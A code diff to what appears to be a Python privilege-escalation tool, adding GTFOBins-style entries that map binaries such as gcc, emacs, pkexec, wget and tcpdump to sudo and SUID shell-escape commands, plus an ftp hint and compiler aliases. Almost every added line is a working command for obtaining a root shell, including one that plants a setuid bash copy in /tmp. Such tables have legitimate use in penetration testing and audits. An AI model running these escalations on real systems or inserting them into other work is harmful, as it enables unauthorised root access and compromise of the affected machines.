@@ -93,6 +93,17 @@ GTFOBINS: dict[str, dict[str, str]] = {
         "capabilities": "{p} -nx -ex 'python import os; os.setuid(0); os.execl(\"/bin/sh\",\"sh\",\"-p\")' -ex quit",
     },
     "make": {"sudo": "COMMAND='/bin/sh'; sudo {p} -s --eval=$'x:\\n\\t-'\"$COMMAND\""},
+    "gcc": {"sudo": "sudo {p} -wrapper /bin/sh,-s ."},
+    "emacs": {"sudo": "sudo {p} -Q -nw --eval '(term \"/bin/sh\")'"},
+    "screen": {"sudo": "sudo {p}"},
+    "rlwrap": {"sudo": "sudo {p} /bin/sh"},
+    "logsave": {"sudo": "sudo {p} /dev/null /bin/sh", "suid": "{p} /dev/null /bin/sh -p"},
+    "taskset": {"sudo": "sudo {p} 1 /bin/sh", "suid": "{p} 1 /bin/sh -p"},
+    "cpulimit": {"sudo": "sudo {p} -l 100 -f -- /bin/sh"},
+    "pkexec": {"sudo": "sudo {p} /bin/sh"},
+    "ftp": {"sudo": "sudo {p}"},
+    "wget": {"sudo": "TF=$(mktemp); printf '#!/bin/sh\\n/bin/sh 1>&0 2>&0\\n' > $TF; chmod +x $TF; sudo {p} --use-askpass=$TF 0"},
+    "tcpdump": {"sudo": "echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > /tmp/x.sh; chmod +x /tmp/x.sh; sudo {p} -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/x.sh -Z root; /tmp/rootbash -p"},
     "systemctl": {"sudo": "# create a unit whose ExecStart runs your command, then: sudo {p} link /path/to/unit && sudo {p} start <unit>"},
     "journalctl": {"sudo": "sudo {p}  # pages via less; then: !/bin/sh"},
     "apt": {"sudo": "sudo {p} changelog apt  # then: !/bin/sh"},
@@ -164,12 +175,13 @@ HINTS = {
     "vi": "if :! is blocked, try:  :set shell=/bin/sh  then  :shell",
     "psql": "at the prompt, type:  \\! /bin/sh",
     "tclsh": "at the % prompt, type:  exec /bin/sh <@stdin >@stdout 2>@stderr",
+    "ftp": "at the ftp> prompt, type:  !/bin/sh",
 }
 
 
 # Distro-specific names that are really a known binary.
 ALIASES = {"vim.basic": "vim", "vim.tiny": "vim", "view": "vim", "rview": "vim",
-           "mawk": "awk", "python3m": "python3"}
+           "mawk": "awk", "python3m": "python3", "cc": "gcc", "g++": "gcc"}
 
 
 def normalise(name: str) -> str:
